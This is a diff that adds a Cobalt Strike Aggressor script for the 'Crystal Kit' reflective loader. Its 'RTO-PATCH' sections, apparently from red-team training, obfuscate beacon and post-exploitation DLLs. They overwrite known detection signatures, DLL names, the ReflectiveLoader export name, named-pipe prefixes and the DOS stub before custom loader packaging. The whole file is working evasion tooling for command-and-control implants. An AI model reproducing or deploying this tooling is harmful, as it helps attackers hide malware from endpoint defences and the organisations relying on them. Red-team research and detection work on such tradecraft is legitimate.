@@ -1,0 +1,175 @@
+debug ( 0 );                                          # RTO-PATCH: was debug(7); no noisy console spam
+
+import crystalpalace.spec.* from: crystalpalace.jar;
+import java.util.HashMap;
+
+sub print_info {
+   println ( formatDate ( "[HH:mm:ss] " ) . "\cE[Crystal Kit]\o " . $1 );
+}
+
+set BEACON_RDLL_GENERATE
+{
+    local ( '$beacon $arch $spec_path $spec $final' );
+
+    $beacon = $2;
+    $arch   = $3;
+
+    if ( $arch eq "x86" )
+    {
+        warn ( "Crystal Kit is x64 only" );
+        return $null;
+    }
+
+    print_info ( "BEACON_RDLL_GENERATE" );
+
+# --- RTO-PATCH BEGIN: beacon DLL string / signature obfuscation -------------
+$beacon = strrep_pad ( $beacon, "beacon.x64.dll", "bacon.x64.dll" );
+$beacon = strrep_pad ( $beacon, "%02d/%02d/%02d", "%02d/%02d/%04d" );
+$beacon = strrep_pad ( $beacon, "%s as %s\\%s: %d", "%s - %s\\%s (%d)" );
+$beacon = strrep_pad ( $beacon, "\x48\x89\x5C\x24\x08\x57\x48\x83\xEC\x20\x48\x8B\x59\x10\x48\x8B\xF9\x48\x8B\x49\x08\xFF\x17\x33\xD2\x41\xB8\x00\x80\x00\x00", "\x48\x89\x5C\x24\x08\x57\x48\x83\xEC\x20\x48\x8B\x59\x10\x48\x8B\xF9\x48\x8B\x49\x08\xFF\x17\x33\xD2\x41\xB8\x01\x80\x00\x00" );
+# RTO-PATCH additions (same length-preserving technique, module 4 tradecraft):
+$beacon = strrep_pad ( $beacon, "ReflectiveLoader", "legitLoader" );         # CS 4.5+ export name
+$beacon = strrep_pad ( $beacon, "This program cannot be run in DOS mode.", "" );  # stock MZ stub text
+# --- RTO-PATCH END ------------------------------------------------------------
+
+    # get path to spec file
+    $spec_path = getFileProper ( script_resource ( "udrl" ), "loader.spec" );
+
+    # parse the spec
+    $spec = [ LinkSpec Parse: $spec_path ];
+
+    # apply the spec
+    $final = [ $spec run: $beacon, [ new HashMap ] ];
+
+    if ( strlen ( $final ) == 0 )
+    {
+        warn ( "Failed to build payload" );
+        return $null;
+    }
+
+    return $final;
+}
+
+set BEACON_RDLL_SIZE {
+   return "0";
+}
+
+set BEACON_RDLL_GENERATE_LOCAL
+{
+    local ( '$beacon $arch $spec_path $spec $final' );
+
+    $beacon = $2;
+    $arch   = $3;
+
+    if ( $arch eq "x86" )
+    {
+        warn ( "Crystal Kit is x64 only" );
+        return $null;
+    }
+
+    print_info ( "BEACON_RDLL_GENERATE_LOCAL" );
+
+# --- RTO-PATCH BEGIN: identical replacements for locally-spawned beacons ------
+$beacon = strrep_pad ( $beacon, "beacon.x64.dll", "bacon.x64.dll" );
+$beacon = strrep_pad ( $beacon, "%02d/%02d/%02d", "%02d/%02d/%04d" );
+$beacon = strrep_pad ( $beacon, "%s as %s\\%s: %d", "%s - %s\\%s (%d)" );
+$beacon = strrep_pad ( $beacon, "\x48\x89\x5C\x24\x08\x57\x48\x83\xEC\x20\x48\x8B\x59\x10\x48\x8B\xF9\x48\x8B\x49\x08\xFF\x17\x33\xD2\x41\xB8\x00\x80\x00\x00", "\x48\x89\x5C\x24\x08\x57\x48\x83\xEC\x20\x48\x8B\x59\x10\x48\x8B\xF9\x48\x8B\x49\x08\xFF\x17\x33\xD2\x41\xB8\x01\x80\x00\x00" );
+$beacon = strrep_pad ( $beacon, "ReflectiveLoader", "legitLoader" );
+$beacon = strrep_pad ( $beacon, "This program cannot be run in DOS mode.", "" );
+# --- RTO-PATCH END -------------------------------------------------------------
+
+    # get path to spec file
+    $spec_path = getFileProper ( script_resource ( "udrl" ), "loader.spec" );
+
+    # parse the spec
+    $spec = [ LinkSpec Parse: $spec_path ];
+
+    # apply the spec
+    $final = [ $spec run: $beacon, [ new HashMap ] ];
+
+    if ( strlen ( $final ) == 0 )
+    {
+        warn ( "Failed to build payload" );
+        return $null;
+    }
+
+    return $final;
+}
+
+set POSTEX_RDLL_GENERATE
+{
+    local ( '$postex $arch $spec_path $spec $final' );
+
+    $postex = $2;
+    $arch   = $3;
+
+    if ( $arch eq "x86" )
+    {
+        warn ( "Crystal Kit is x64 only" );
+        return $null;
+    }
+
+    print_info ( "POSTEX_RDLL_GENERATE" );
+
+# --- RTO-PATCH BEGIN: post-ex DLL string obfuscation --------------------------
+    $postex = strrep_pad ( $postex, "w/hr", "err" );
+    $postex = strrep_pad ( $postex, "[-]", "[!]" );
+    $postex = strrep_pad ( $postex, "ReflectiveLoader", "legitLoader" );
+    $postex = strrep_pad ( $postex, "invokeassembly.x64.dll", "revokeassembly.x64.dll" );
+    $postex = strrep_pad ( $postex, "powershell.x64.dll", "weakshell.x64.dll" );
+# RTO-PATCH additions (length-preserving, same rules as above):
+    $postex = strrep_pad ( $postex, "MSSE-", "SSCE-" );                       # msagent pipe prefix
+    $postex = strrep_pad ( $postex, "status_", "state_" );                    # default pipename prefix
+    $postex = strrep_pad ( $postex, "beacon.x64.dll", "bacon.x64.dll" );      # embedded in some task strings
+    $postex = strrep_pad ( $postex, "This program cannot be run in DOS mode.", "" );
+# --- RTO-PATCH END -------------------------------------------------------------
+
+    # get path to spec file
+    $spec_path = getFileProper ( script_resource ( "postex" ), "loader.spec" );
+
+    # parse the spec
+    $spec = [ LinkSpec Parse: $spec_path ];
+
+    # apply the spec
+    $final = [ $spec run: $postex, [ new HashMap ] ];
+
+    if ( strlen ( $final ) == 0 )
+    {
+       warn ( "Failed to build package" );
+       return $null;
+    }
+
+    return $final;
+}
+
+sub strrep_pad
+{
+    local ( '$input_dll $original_byte_sequence $new_byte_sequence $original_byte_sequence_length $new_byte_sequence_length $difference $padding $new_byte_sequence_padded' );
+
+    $input_dll              = $1;
+    $original_byte_sequence = $2;
+    $new_byte_sequence      = $3;
+
+    $original_byte_sequence_length = strlen ( $original_byte_sequence );
+    $new_byte_sequence_length      = strlen ( $new_byte_sequence );
+
+    if ( $new_byte_sequence_length > $original_byte_sequence_length )
+    {
+        warn ( "Input string is too large" );
+        return $null;
+    }
+
+    $difference = $original_byte_sequence_length - $new_byte_sequence_length;
+
+    if ( $difference != 0 )
+    {
+        $padding = "\x00" x $difference;
+        $new_byte_sequence_padded = $new_byte_sequence . $padding;
+    }
+    else
+    {
+        $new_byte_sequence_padded = $new_byte_sequence;
+    }
+
+    return strrep ( $input_dll, $original_byte_sequence, $new_byte_sequence_padded );
+}
